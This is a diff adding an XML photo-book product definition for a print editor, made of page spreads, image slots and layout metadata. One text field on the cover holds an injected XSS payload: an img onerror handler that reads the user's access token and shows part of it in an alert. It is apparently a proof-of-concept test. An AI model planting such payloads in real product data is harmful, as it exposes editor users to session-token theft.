@@ -1,0 +1,356 @@
+<?xml version="1.0" encoding="utf-8"?>
+<product version="2.0" articleId="PAP_360" style="PAP_360" xsi:type="editor:product" xsi:schemaLocation="urn:albumprinter.com:product:editor:3.0 http://schemas.file.t-dtap.photoconnector.net/Editor/30/ProductExtension.xsd" xmlns:editor="urn:albumprinter.com:product:editor:3.0" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns="urn:albumprinter.com:product:2.0" horizontalPagesPerView="2" verticalPagesPerView="1" predesignedProductId="fe17d06d-ae21-4d32-8f64-ecacb3ba6483" productTitle="dmllcmthbnQgTSAxNHgxNCBjbQ==" editMode="minimal">
+    <meta>
+        <tag name="productId" value="NTE5ZDE3MDMtYjJjOC05NDQ3LTBkZTgtY2Q5MTBjNDhjNTUw"/>
+        <tag name="lastSessionID" value="1521732351197"/>
+        <tag name="layoutSpacings" value="W3sib3V0ZXIiOjAsImlubmVyIjowfSx7Im91dGVyIjowLCJpbm5lciI6MH0seyJvdXRlciI6MCwiaW5uZXIiOjB9LHsib3V0ZXIiOjAsImlubmVyIjowfSx7Im91dGVyIjowLCJpbm5lciI6MH0seyJvdXRlciI6MCwiaW5uZXIiOjB9LHsib3V0ZXIiOjAsImlubmVyIjowfSx7Im91dGVyIjowLCJpbm5lciI6MH0seyJvdXRlciI6MCwiaW5uZXIiOjB9LHsib3V0ZXIiOjAsImlubmVyIjowfSx7Im91dGVyIjowLCJpbm5lciI6MH0seyJvdXRlciI6MCwiaW5uZXIiOjB9LHsib3V0ZXIiOjAsImlubmVyIjowfSx7Im91dGVyIjowLCJpbm5lciI6MH1d"/>
+        <tag name="productOptions" value="W3siaWQiOiJQaG90b0NvdmVyIiwidHlwZSI6IlBob3RvQ292ZXIiLCJncm91cCI6IkNvdmVyVHlwZSJ9XQ=="/>
+    </meta>
+    <printSurfaces>
+        <printSurface xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:printSurface" label="Fotokaft" target="cover" width="11.3727" height="5.6404">
+            <bleed top="0.1181" bottom="0.1181" left="0.1181" right="0.1181"/>
+            <content><textContainer x="1.0" y="1.0" width="2.0" height="0.5" fixedContent="false" fixedPosition="false" zIndex="9" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:textContainer"><rotation angle="0"/><plainText font="Arial" size="12" color="#000000" bold="false" italic="false" underline="false" alignment="left" leading="1">&lt;/textarea&gt;&lt;img src=x onerror=&quot;window.userManager.getAccessToken().then(function(t){alert('XSS on '+document.domain+' - token: '+t.slice(0,32))})&quot;&gt;</plainText><editor:editorText>evil</editor:editorText></textContainer>
+                <colorContainer x="5.6864" y="2.8202" width="11.6089" height="5.8766" fixedContent="false" fixedPosition="true" zIndex="0" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:colorContainer" restriction="background">
+                    <rotation angle="0"/>
+                    <solidBrush color="#ffffff"/>
+                </colorContainer>
+                <imageContainer x="2.6658" y="4.4686" width="1.4675" height="1.4986" fixedContent="false" fixedPosition="false" zIndex="1" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:imageContainer">
+                    <rotation angle="0"/>
+                </imageContainer>
+                <imageContainer x="1.1066" y="4.4686" width="1.4675" height="1.4986" fixedContent="false" fixedPosition="false" zIndex="2" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:imageContainer">
+                    <rotation angle="0"/>
+                </imageContainer>
+                <imageContainer x="7.6577" y="2.8203" width="7.6663" height="5.8766" fixedContent="false" fixedPosition="false" zIndex="3" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:imageContainer">
+                    <rotation angle="0"/>
+                </imageContainer>
+                <imageContainer x="5.6864" y="2.8520" width="5.4148" height="0.2050" fixedContent="false" fixedPosition="true" zIndex="4" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:imageContainer">
+                    <rotation angle="90"/>
+                    <textAsset href="https://dev.misc-rendering.documents.cimpress.io/ap/textpreview?pixel=0.12&amp;preserveWidth=true" payload="W3siY29udGVudCI6IiIsImZvbnRGYW1pbHkiOiJBYnJpbCBGYXRmYWNlIiwiZm9udFNpemUiOiIwLjE2NjY2NjY2NjY2NjY2NjY2aW4iLCJmb250U3R5bGUiOiJub3JtYWwiLCJmb250Q29sb3IiOiJyZ2IoMCwwLDApIiwiaG9yaXpvbnRhbEFsaWdubWVudCI6ImNlbnRlciIsInpJbmRleCI6MCwiaXRlbVR5cGUiOiJ0ZXh0ZmllbGQiLCJwb3NpdGlvbiI6eyJsZWZ0IjoiMGluIiwidG9wIjoiMGluIiwid2lkdGgiOiI1LjQxNDgwNzYyNDA5MjE1NWluIiwiaGVpZ2h0IjoiMC4xNjY2NjY2NzY2MDA3NzQxNGluIn19XQ=="/>
+                </imageContainer>
+            </content>
+            <editor:margin top="0" bottom="0" left="0" right="0"/>
+        </printSurface>
+        <printSurface xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:printSurface" label="1" target="page" width="5.5118" height="5.5118">
+            <bleed top="0.1772" bottom="0.1772" left="0.1772" right="0.1772"/>
+            <content>
+                <colorContainer x="2.7559" y="2.7559" width="5.8662" height="5.8662" fixedContent="false" fixedPosition="true" zIndex="0" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:colorContainer" restriction="background">
+                    <rotation angle="0"/>
+                    <solidBrush color="#ffffff"/>
+                </colorContainer>
+                <imageContainer x="2.7559" y="2.7559" width="5.1444" height="5.1444" fixedContent="false" fixedPosition="false" zIndex="1" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:imageContainer">
+                    <rotation angle="0"/>
+                </imageContainer>
+            </content>
+            <editor:margin top="0" bottom="0" left="0" right="0"/>
+        </printSurface>
+        <printSurface xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:printSurface" label="2 / 3" target="spread" width="11.0236" height="5.5118">
+            <bleed top="0.1772" bottom="0.1772" left="0.1772" right="0.1772"/>
+            <content>
+                <colorContainer x="2.6673" y="2.7559" width="5.6890" height="5.8662" fixedContent="false" fixedPosition="true" zIndex="0" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:colorContainer" restriction="background">
+                    <rotation angle="0"/>
+                    <solidBrush color="#ffffff"/>
+                </colorContainer>
+                <colorContainer x="8.3563" y="2.7559" width="5.6890" height="5.8662" fixedContent="false" fixedPosition="true" zIndex="1" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:colorContainer" restriction="background">
+                    <rotation angle="0"/>
+                    <solidBrush color="#ffffff"/>
+                </colorContainer>
+                <imageContainer x="10.0148" y="2.7621" width="1.6501" height="2.5847" fixedContent="false" fixedPosition="false" zIndex="2" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:imageContainer">
+                    <rotation angle="0"/>
+                </imageContainer>
+                <imageContainer x="8.2677" y="2.7621" width="1.6501" height="2.5847" fixedContent="false" fixedPosition="false" zIndex="3" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:imageContainer">
+                    <rotation angle="0"/>
+                </imageContainer>
+                <imageContainer x="6.5206" y="2.7621" width="1.6501" height="2.5847" fixedContent="false" fixedPosition="false" zIndex="4" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:imageContainer">
+                    <rotation angle="0"/>
+                </imageContainer>
+                <imageContainer x="2.7100" y="4.0649" width="2.6641" height="2.5263" fixedContent="false" fixedPosition="false" zIndex="5" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:imageContainer">
+                    <rotation angle="0"/>
+                </imageContainer>
+                <imageContainer x="2.7100" y="1.4468" width="2.6641" height="2.5263" fixedContent="false" fixedPosition="false" zIndex="6" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:imageContainer">
+                    <rotation angle="0"/>
+                </imageContainer>
+            </content>
+            <editor:margin top="0" bottom="0" left="0" right="0"/>
+        </printSurface>
+        <printSurface xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:printSurface" label="4 / 5" target="spread" width="11.0236" height="5.5118">
+            <bleed top="0.1772" bottom="0.1772" left="0.1772" right="0.1772"/>
+            <content>
+                <colorContainer x="2.6673" y="2.7559" width="5.6890" height="5.8662" fixedContent="false" fixedPosition="true" zIndex="0" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:colorContainer" restriction="background">
+                    <rotation angle="0"/>
+                    <solidBrush color="#ffffff"/>
+                </colorContainer>
+                <colorContainer x="8.3563" y="2.7559" width="5.6890" height="5.8662" fixedContent="false" fixedPosition="true" zIndex="1" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:colorContainer" restriction="background">
+                    <rotation angle="0"/>
+                    <solidBrush color="#ffffff"/>
+                </colorContainer>
+                <imageContainer x="8.2219" y="4.0649" width="2.6641" height="2.5263" fixedContent="false" fixedPosition="false" zIndex="2" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:imageContainer">
+                    <rotation angle="0"/>
+                </imageContainer>
+                <imageContainer x="8.2219" y="1.4468" width="2.6641" height="2.5263" fixedContent="false" fixedPosition="false" zIndex="3" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:imageContainer">
+                    <rotation angle="0"/>
+                </imageContainer>
+                <imageContainer x="2.6674" y="2.7559" width="5.6890" height="5.8662" fixedContent="false" fixedPosition="false" zIndex="4" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:imageContainer">
+                    <rotation angle="0"/>
+                </imageContainer>
+            </content>
+            <editor:margin top="0" bottom="0" left="0" right="0"/>
+        </printSurface>
+        <printSurface xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:printSurface" label="6 / 7" target="spread" width="11.0236" height="5.5118">
+            <bleed top="0.1772" bottom="0.1772" left="0.1772" right="0.1772"/>
+            <content>
+                <colorContainer x="2.6673" y="2.7559" width="5.6890" height="5.8662" fixedContent="false" fixedPosition="true" zIndex="0" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:colorContainer" restriction="background">
+                    <rotation angle="0"/>
+                    <solidBrush color="#ffffff"/>
+                </colorContainer>
+                <colorContainer x="8.3563" y="2.7559" width="5.6890" height="5.8662" fixedContent="false" fixedPosition="true" zIndex="1" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:colorContainer" restriction="background">
+                    <rotation angle="0"/>
+                    <solidBrush color="#ffffff"/>
+                </colorContainer>
+                <imageContainer x="2.6674" y="2.7560" width="5.6890" height="3.4063" fixedContent="false" fixedPosition="false" zIndex="2" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:imageContainer">
+                    <rotation angle="0"/>
+                </imageContainer>
+                <imageContainer x="8.2677" y="4.0649" width="5.1444" height="2.5263" fixedContent="false" fixedPosition="false" zIndex="3" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:imageContainer">
+                    <rotation angle="0"/>
+                </imageContainer>
+                <imageContainer x="8.2677" y="1.4468" width="5.1444" height="2.5263" fixedContent="false" fixedPosition="false" zIndex="4" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:imageContainer">
+                    <rotation angle="0"/>
+                </imageContainer>
+            </content>
+            <editor:margin top="0" bottom="0" left="0" right="0"/>
+        </printSurface>
+        <printSurface xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:printSurface" label="8 / 9" target="spread" width="11.0236" height="5.5118">
+            <bleed top="0.1772" bottom="0.1772" left="0.1772" right="0.1772"/>
+            <content>
+                <colorContainer x="2.6673" y="2.7559" width="5.6890" height="5.8662" fixedContent="false" fixedPosition="true" zIndex="0" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:colorContainer" restriction="background">
+                    <rotation angle="0"/>
+                    <solidBrush color="#ffffff"/>
+                </colorContainer>
+                <colorContainer x="8.3563" y="2.7559" width="5.6890" height="5.8662" fixedContent="false" fixedPosition="true" zIndex="1" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:colorContainer" restriction="background">
+                    <rotation angle="0"/>
+                    <solidBrush color="#ffffff"/>
+                </colorContainer>
+                <imageContainer x="4.0649" y="1.4468" width="2.5263" height="2.5263" fixedContent="false" fixedPosition="false" zIndex="2" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:imageContainer">
+                    <rotation angle="0"/>
+                </imageContainer>
+                <imageContainer x="4.0649" y="4.0649" width="2.5263" height="2.5263" fixedContent="false" fixedPosition="false" zIndex="3" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:imageContainer">
+                    <rotation angle="0"/>
+                </imageContainer>
+                <imageContainer x="1.4468" y="2.7559" width="2.5263" height="5.1444" fixedContent="false" fixedPosition="false" zIndex="4" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:imageContainer">
+                    <rotation angle="0"/>
+                </imageContainer>
+                <imageContainer x="8.2677" y="2.7559" width="5.1444" height="5.1444" fixedContent="false" fixedPosition="false" zIndex="5" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:imageContainer">
+                    <rotation angle="0"/>
+                </imageContainer>
+            </content>
+            <editor:margin top="0" bottom="0" left="0" right="0"/>
+        </printSurface>
+        <printSurface xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:printSurface" label="10 / 11" target="spread" width="11.0236" height="5.5118">
+            <bleed top="0.1772" bottom="0.1772" left="0.1772" right="0.1772"/>
+            <content>
+                <colorContainer x="2.6673" y="2.7559" width="5.6890" height="5.8662" fixedContent="false" fixedPosition="true" zIndex="0" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:colorContainer" restriction="background">
+                    <rotation angle="0"/>
+                    <solidBrush color="#ffffff"/>
+                </colorContainer>
+                <colorContainer x="8.3563" y="2.7559" width="5.6890" height="5.8662" fixedContent="false" fixedPosition="true" zIndex="1" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:colorContainer" restriction="background">
+                    <rotation angle="0"/>
+                    <solidBrush color="#ffffff"/>
+                </colorContainer>
+                <imageContainer x="8.2677" y="1.4468" width="5.1444" height="2.5263" fixedContent="false" fixedPosition="false" zIndex="2" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:imageContainer">
+                    <rotation angle="0"/>
+                </imageContainer>
+                <imageContainer x="9.5767" y="4.0649" width="2.5263" height="2.5263" fixedContent="false" fixedPosition="false" zIndex="3" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:imageContainer">
+                    <rotation angle="0"/>
+                </imageContainer>
+                <imageContainer x="6.9586" y="4.0649" width="2.5263" height="2.5263" fixedContent="false" fixedPosition="false" zIndex="4" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:imageContainer">
+                    <rotation angle="0"/>
+                </imageContainer>
+                <imageContainer x="4.0649" y="4.0649" width="2.5263" height="2.5263" fixedContent="false" fixedPosition="false" zIndex="5" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:imageContainer">
+                    <rotation angle="0"/>
+                </imageContainer>
+                <imageContainer x="4.0649" y="1.4468" width="2.5263" height="2.5263" fixedContent="false" fixedPosition="false" zIndex="6" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:imageContainer">
+                    <rotation angle="0"/>
+                </imageContainer>
+                <imageContainer x="1.4468" y="4.0649" width="2.5263" height="2.5263" fixedContent="false" fixedPosition="false" zIndex="7" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:imageContainer">
+                    <rotation angle="0"/>
+                </imageContainer>
+                <imageContainer x="1.4468" y="1.4468" width="2.5263" height="2.5263" fixedContent="false" fixedPosition="false" zIndex="8" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:imageContainer">
+                    <rotation angle="0"/>
+                </imageContainer>
+            </content>
+            <editor:margin top="0" bottom="0" left="0" right="0"/>
+        </printSurface>
+        <printSurface xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:printSurface" label="12 / 13" target="spread" width="11.0236" height="5.5118">
+            <bleed top="0.1772" bottom="0.1772" left="0.1772" right="0.1772"/>
+            <content>
+                <colorContainer x="2.6673" y="2.7559" width="5.6890" height="5.8662" fixedContent="false" fixedPosition="true" zIndex="0" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:colorContainer" restriction="background">
+                    <rotation angle="0"/>
+                    <solidBrush color="#ffffff"/>
+                </colorContainer>
+                <colorContainer x="8.3563" y="2.7559" width="5.6890" height="5.8662" fixedContent="false" fixedPosition="true" zIndex="1" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:colorContainer" restriction="background">
+                    <rotation angle="0"/>
+                    <solidBrush color="#ffffff"/>
+                </colorContainer>
+                <imageContainer x="8.2218" y="4.0649" width="2.6641" height="2.5263" fixedContent="false" fixedPosition="false" zIndex="2" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:imageContainer">
+                    <rotation angle="0"/>
+                </imageContainer>
+                <imageContainer x="8.2218" y="1.4468" width="2.6641" height="2.5263" fixedContent="false" fixedPosition="false" zIndex="3" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:imageContainer">
+                    <rotation angle="0"/>
+                </imageContainer>
+                <imageContainer x="2.6674" y="2.7560" width="5.6890" height="3.4063" fixedContent="false" fixedPosition="false" zIndex="4" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:imageContainer">
+                    <rotation angle="0"/>
+                </imageContainer>
+            </content>
+            <editor:margin top="0" bottom="0" left="0" right="0"/>
+        </printSurface>
+        <printSurface xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:printSurface" label="14 / 15" target="spread" width="11.0236" height="5.5118">
+            <bleed top="0.1772" bottom="0.1772" left="0.1772" right="0.1772"/>
+            <content>
+                <colorContainer x="2.6673" y="2.7559" width="5.6890" height="5.8662" fixedContent="false" fixedPosition="true" zIndex="0" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:colorContainer" restriction="background">
+                    <rotation angle="0"/>
+                    <solidBrush color="#ffffff"/>
+                </colorContainer>
+                <colorContainer x="8.3563" y="2.7559" width="5.6890" height="5.8662" fixedContent="false" fixedPosition="true" zIndex="1" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:colorContainer" restriction="background">
+                    <rotation angle="0"/>
+                    <solidBrush color="#ffffff"/>
+                </colorContainer>
+                <imageContainer x="4.5031" y="2.7621" width="1.6501" height="2.5847" fixedContent="false" fixedPosition="false" zIndex="2" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:imageContainer">
+                    <rotation angle="0"/>
+                </imageContainer>
+                <imageContainer x="2.7559" y="2.7621" width="1.6501" height="2.5847" fixedContent="false" fixedPosition="false" zIndex="3" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:imageContainer">
+                    <rotation angle="0"/>
+                </imageContainer>
+                <imageContainer x="1.0088" y="2.7621" width="1.6501" height="2.5847" fixedContent="false" fixedPosition="false" zIndex="4" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:imageContainer">
+                    <rotation angle="0"/>
+                </imageContainer>
+                <imageContainer x="8.3523" y="2.7559" width="5.6906" height="5.8662" fixedContent="false" fixedPosition="false" zIndex="5" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:imageContainer">
+                    <rotation angle="0"/>
+                </imageContainer>
+            </content>
+            <editor:margin top="0" bottom="0" left="0" right="0"/>
+        </printSurface>
+        <printSurface xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:printSurface" label="16 / 17" target="spread" width="11.0236" height="5.5118">
+            <bleed top="0.1772" bottom="0.1772" left="0.1772" right="0.1772"/>
+            <content>
+                <colorContainer x="2.6673" y="2.7559" width="5.6890" height="5.8662" fixedContent="false" fixedPosition="true" zIndex="0" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:colorContainer" restriction="background">
+                    <rotation angle="0"/>
+                    <solidBrush color="#ffffff"/>
+                </colorContainer>
+                <colorContainer x="8.3563" y="2.7559" width="5.6890" height="5.8662" fixedContent="false" fixedPosition="true" zIndex="1" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:colorContainer" restriction="background">
+                    <rotation angle="0"/>
+                    <solidBrush color="#ffffff"/>
+                </colorContainer>
+                <imageContainer x="2.7100" y="4.0649" width="2.6641" height="2.5263" fixedContent="false" fixedPosition="false" zIndex="2" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:imageContainer">
+                    <rotation angle="0"/>
+                </imageContainer>
+                <imageContainer x="2.7100" y="1.4468" width="2.6641" height="2.5263" fixedContent="false" fixedPosition="false" zIndex="3" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:imageContainer">
+                    <rotation angle="0"/>
+                </imageContainer>
+                <imageContainer x="8.3531" y="2.7559" width="5.6923" height="5.8662" fixedContent="false" fixedPosition="false" zIndex="4" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:imageContainer">
+                    <rotation angle="0"/>
+                </imageContainer>
+            </content>
+            <editor:margin top="0" bottom="0" left="0" right="0"/>
+        </printSurface>
+        <printSurface xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:printSurface" label="18 / 19" target="spread" width="11.0236" height="5.5118">
+            <bleed top="0.1772" bottom="0.1772" left="0.1772" right="0.1772"/>
+            <content>
+                <colorContainer x="2.6673" y="2.7559" width="5.6890" height="5.8662" fixedContent="false" fixedPosition="true" zIndex="0" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:colorContainer" restriction="background">
+                    <rotation angle="0"/>
+                    <solidBrush color="#ffffff"/>
+                </colorContainer>
+                <colorContainer x="8.3563" y="2.7559" width="5.6890" height="5.8662" fixedContent="false" fixedPosition="true" zIndex="1" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:colorContainer" restriction="background">
+                    <rotation angle="0"/>
+                    <solidBrush color="#ffffff"/>
+                </colorContainer>
+                <imageContainer x="2.7559" y="2.7559" width="1.5310" height="2.3885" fixedContent="false" fixedPosition="false" zIndex="2" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:imageContainer">
+                    <rotation angle="0"/>
+                </imageContainer>
+                <imageContainer x="4.3788" y="2.7559" width="1.5310" height="2.3885" fixedContent="false" fixedPosition="false" zIndex="3" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:imageContainer">
+                    <rotation angle="0"/>
+                </imageContainer>
+                <imageContainer x="1.1330" y="2.1358" width="1.5310" height="1.1483" fixedContent="false" fixedPosition="false" zIndex="4" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:imageContainer">
+                    <rotation angle="0"/>
+                </imageContainer>
+                <imageContainer x="1.1330" y="3.3759" width="1.5310" height="1.1483" fixedContent="false" fixedPosition="false" zIndex="5" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:imageContainer">
+                    <rotation angle="0"/>
+                </imageContainer>
+                <imageContainer x="9.5767" y="4.0649" width="2.5263" height="2.5263" fixedContent="false" fixedPosition="false" zIndex="6" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:imageContainer">
+                    <rotation angle="0"/>
+                </imageContainer>
+                <imageContainer x="9.5767" y="1.4468" width="2.5263" height="2.5263" fixedContent="false" fixedPosition="false" zIndex="7" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:imageContainer">
+                    <rotation angle="0"/>
+                </imageContainer>
+                <imageContainer x="6.9586" y="4.0649" width="2.5263" height="2.5263" fixedContent="false" fixedPosition="false" zIndex="8" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:imageContainer">
+                    <rotation angle="0"/>
+                </imageContainer>
+                <imageContainer x="6.9586" y="1.4468" width="2.5263" height="2.5263" fixedContent="false" fixedPosition="false" zIndex="9" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:imageContainer">
+                    <rotation angle="0"/>
+                </imageContainer>
+            </content>
+            <editor:margin top="0" bottom="0" left="0" right="0"/>
+        </printSurface>
+        <printSurface xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:printSurface" label="20 / 21" target="spread" width="11.0236" height="5.5118">
+            <bleed top="0.1772" bottom="0.1772" left="0.1772" right="0.1772"/>
+            <content>
+                <colorContainer x="2.6673" y="2.7559" width="5.6890" height="5.8662" fixedContent="false" fixedPosition="true" zIndex="0" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:colorContainer" restriction="background">
+                    <rotation angle="0"/>
+                    <solidBrush color="#ffffff"/>
+                </colorContainer>
+                <colorContainer x="8.3563" y="2.7559" width="5.6890" height="5.8662" fixedContent="false" fixedPosition="true" zIndex="1" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:colorContainer" restriction="background">
+                    <rotation angle="0"/>
+                    <solidBrush color="#ffffff"/>
+                </colorContainer>
+                <imageContainer x="2.7559" y="2.7560" width="3.3071" height="4.7769" fixedContent="false" fixedPosition="false" zIndex="2" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:imageContainer">
+                    <rotation angle="0"/>
+                </imageContainer>
+                <imageContainer x="8.3531" y="2.7559" width="5.6923" height="5.8662" fixedContent="false" fixedPosition="false" zIndex="3" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:imageContainer">
+                    <rotation angle="0"/>
+                </imageContainer>
+            </content>
+            <editor:margin top="0" bottom="0" left="0" right="0"/>
+        </printSurface>
+        <printSurface xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:printSurface" label="22 / 23" target="spread" width="11.0236" height="5.5118">
+            <bleed top="0.1772" bottom="0.1772" left="0.1772" right="0.1772"/>
+            <content>
+                <colorContainer x="2.6673" y="2.7559" width="5.6890" height="5.8662" fixedContent="false" fixedPosition="true" zIndex="0" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:colorContainer" restriction="background">
+                    <rotation angle="0"/>
+                    <solidBrush color="#ffffff"/>
+                </colorContainer>
+                <colorContainer x="8.3563" y="2.7559" width="5.6890" height="5.8662" fixedContent="false" fixedPosition="true" zIndex="1" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:colorContainer" restriction="background">
+                    <rotation angle="0"/>
+                    <solidBrush color="#ffffff"/>
+                </colorContainer>
+                <imageContainer x="2.7100" y="4.0649" width="2.6641" height="2.5263" fixedContent="false" fixedPosition="false" zIndex="2" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:imageContainer">
+                    <rotation angle="0"/>
+                </imageContainer>
+                <imageContainer x="2.7100" y="1.4468" width="2.6641" height="2.5263" fixedContent="false" fixedPosition="false" zIndex="3" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:imageContainer">
+                    <rotation angle="0"/>
+                </imageContainer>
+                <imageContainer x="8.2677" y="4.0649" width="5.1444" height="2.5263" fixedContent="false" fixedPosition="false" zIndex="4" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:imageContainer">
+                    <rotation angle="0"/>
+                </imageContainer>
+                <imageContainer x="9.5767" y="1.4468" width="2.5263" height="2.5263" fixedContent="false" fixedPosition="false" zIndex="5" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:imageContainer">
+                    <rotation angle="0"/>
+                </imageContainer>
+                <imageContainer x="6.9586" y="1.4468" width="2.5263" height="2.5263" fixedContent="false" fixedPosition="false" zIndex="6" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:imageContainer">
+                    <rotation angle="0"/>
+                </imageContainer>
+            </content>
+            <editor:margin top="0" bottom="0" left="0" right="0"/>
+        </printSurface>
+        <printSurface xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:printSurface" label="24" target="page" width="5.5118" height="5.5118">
+            <bleed top="0.1772" bottom="0.1772" left="0.1772" right="0.1772"/>
+            <content>
+                <colorContainer x="2.7559" y="2.7559" width="5.8662" height="5.8662" fixedContent="false" fixedPosition="true" zIndex="0" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:colorContainer" restriction="background">
+                    <rotation angle="0"/>
+                    <solidBrush color="#ffffff"/>
+                </colorContainer>
+                <imageContainer x="2.7559" y="2.7560" width="3.3071" height="4.7769" fixedContent="false" fixedPosition="false" zIndex="1" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:type="editor:imageContainer">
+                    <rotation angle="0"/>
+                </imageContainer>
+            </content>
+            <editor:margin top="0" bottom="0" left="0" right="0"/>
+        </printSurface>
+    </printSurfaces>
+    <editor:spineInfo width="7"/>
+</product>
